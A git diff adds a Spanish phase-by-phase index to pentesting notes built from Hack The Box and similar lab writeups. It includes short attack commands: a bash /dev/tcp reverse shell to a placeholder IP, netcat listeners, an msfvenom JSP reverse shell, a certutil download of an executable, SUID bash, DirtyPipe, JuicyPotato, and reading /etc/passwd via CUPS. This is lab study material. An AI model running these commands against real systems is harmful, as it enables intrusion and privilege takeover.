@@ -14,6 +14,7 @@ máquinas y pasa las notas en crudo; el agente las enriquece y documenta.
 
 ## Índice
 
+0. [Clasificacion por fase](#clasificacion-por-fase)
 1. [Reconocimiento](#1-reconocimiento)
    - 1.1 [Nmap — escaneo de puertos](#11-nmap--escaneo-de-puertos)
    - 1.2 [WhatWeb — fingerprinting web](#12-whatweb--fingerprinting-web)
@@ -66,6 +67,60 @@ máquinas y pasa las notas en crudo; el agente las enriquece y documenta.
 10. [Índice por técnica y herramienta](#10-índice-por-técnica-y-herramienta)
 
 ---
+
+## Clasificacion por fase
+
+*recon / explotacion / escalamiento* — atajo por fase del pentest. Para cada técnica, el writeup real donde se usó.
+El índice granular por herramienta está en [§10](#10-índice-por-técnica-y-herramienta); el flujo lineal en [§8](#8-flujo-típico-cadena-de-herramientas).
+
+### 1. Reconocimiento
+- **Escaneo de puertos / servicios**: `nmap` (`--script http-enum`, `-sU` UDP top-ports) → [§6.6](#66-admirer-htb--adminer--pythonpath-hijack--suid-bash), [§6.8](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups)
+- **Buscar exploits conocidos**: `searchsploit` → [§6.9](#69-arctic-htb--coldfusion-jsp-rce--juicypotato-seimpersonate)
+- **Fuzzing de subdominios / vhost**: `wfuzz -H "Host: FUZZ.<dominio>"` → [§6.7](#67-analytics-ewpt--docker-fingerprinting--fuzzing--proxies)
+- **Crackeo de hashes / contraseñas**: Crackstation → [§6.9](#69-arctic-htb--coldfusion-jsp-rce--juicypotato-seimpersonate)
+- **Captura de tráfico ICMP**: `tcpdump -i <if> icmp -n` → [§6.7](#67-analytics-ewpt--docker-fingerprinting--fuzzing--proxies)
+- **Fingerprinting de tecnologías / OS**: `whatweb`, `gobuster`, TTL con ping → [§1.2](#12-whatweb--fingerprinting-web), [§1.6](#16-os-fingerprinting-con-ping-ttl)
+- **Detección de contenedor / Docker**: `hostname`, `ip a`, `env` (creds), codename/hits → [§6.7](#67-analytics-ewpt--docker-fingerprinting--fuzzing--proxies)
+
+### 2. Explotacion
+- **Web**:
+  - Adminer + `LOAD DATA LOCAL INFILE` → [§6.6](#66-admirer-htb--adminer--pythonpath-hijack--suid-bash)
+  - XSS → `os.system` RCE → SUID bash → [§6.3](#63-xss--osystem-rce--suid-bash)
+  - Dashboard RCE (root) → [§6.4](#64-sea-htb--dashboard-root-rce)
+  - ColdFusion (Adobe) RCE vía JSP (`msfvenom java/jsp_shell_reverse_tcp`) → [§6.9](#69-arctic-htb--coldfusion-jsp-rce--juicypotato-seimpersonate)
+  - Path traversal → [§6.9](#69-arctic-htb--coldfusion-jsp-rce--juicypotato-seimpersonate)
+  - CUPS log injection (`cupsctl ErrorLog=/etc/passwd`) → [§6.8](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups)
+  - Fuzzing / command injection / NoSQL / PDF → [§4](#4-explotación-web)
+- **Reverse shells** (una vez tienes RCE):
+  - `bash -i >& /dev/tcp/<ip>/<port> 0>&1` → [§6.8](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups)
+  - `nc` / `rlwrap nc -nlvp 443` (listener) → [§6.8](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups), [§6.9](#69-arctic-htb--coldfusion-jsp-rce--juicypotato-seimpersonate)
+  - Mejorar a TTY: `python -c 'import pty; pty.spawn("/bin/bash")'` → [§6.8](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups)
+  - `telnet` `exec` (desde impresora) → [§6.8](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups)
+- **Servicios**:
+  - SNMP: `snmpwalk -c public -v2c`, decodificar hex `echo <hex> | xxd -ps -r` → [§6.8](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups)
+  - FTP anónimo (flag desde archivo) → [§6.5](#65-ftp-anónimo-htb--flag-desde-archivo)
+- **Proxy de herramientas por Burp**: `requests` con `proxies=burp` → [§6.7](#67-analytics-ewpt--docker-fingerprinting--fuzzing--proxies)
+
+### 3. Escalamiento de privilegios
+**Linux**
+- **SUID bash**: `os.system('chmod u+s /bin/bash')` → [§6.3](#63-xss--osystem-rce--suid-bash), [§6.6](#66-admirer-htb--adminer--pythonpath-hijack--suid-bash)
+- **PYTHONPATH hijack** (sudo ejecuta script Python) → [§6.6](#66-admirer-htb--adminer--pythonpath-hijack--suid-bash)
+- **DirtyPipe (CVE-2022-0847)**: compilar con `gcc` en /tmp → [§6.8](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups)
+- **Montar sda2** (Docker → root) → [§6.1](#61-escalada-a-root-vía-docker-y-montar-sda2)
+- Básicos: `sudo -l`, enumeración Linux → [§2.1](#21-enumeración-básica-de-linux), [§2.3](#23-escalada-sudo-node)
+
+**Windows**
+- **SeImpersonatePrivilege + JuicyPotato** (`JP.exe -t * -l ...`) → [§6.9](#69-arctic-htb--coldfusion-jsp-rce--juicypotato-seimpersonate)
+- **nc.exe (eternallybored)** para el listener → [§6.9](#69-arctic-htb--coldfusion-jsp-rce--juicypotato-seimpersonate)
+- **certutil** (descargar binarios: `certutil.exe -f -urlcache -split http://<ip>:8000/x.exe`) → [§6.9](#69-arctic-htb--coldfusion-jsp-rce--juicypotato-seimpersonate)
+- Enumeración: `whoami /priv`, `cd C:\`, `dir /r /s user.txt` → [§6.9](#69-arctic-htb--coldfusion-jsp-rce--juicypotato-seimpersonate)
+- Active Directory completo (SMB, GPP, rpcclient, AS-REP, Kerberoasting, psexec) → [§7](#7-windows--active-directory)
+
+**Transferencia de archivos / pivoting (ambos SO)**
+- `python3 -m http.server 8000` (servir .exe) → [§6.8](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups), [§6.9](#69-arctic-htb--coldfusion-jsp-rce--juicypotato-seimpersonate)
+- `wget` → [§6.8](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups)
+- **chisel** (túnel server/client `R:4444:localhost:4444`) → [§6.8](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups)
+- SSH `-L` → [§5.1](#51-túneles-y-reenvío-de-puertos-con-ssh)
 
 # 1. Reconocimiento
 
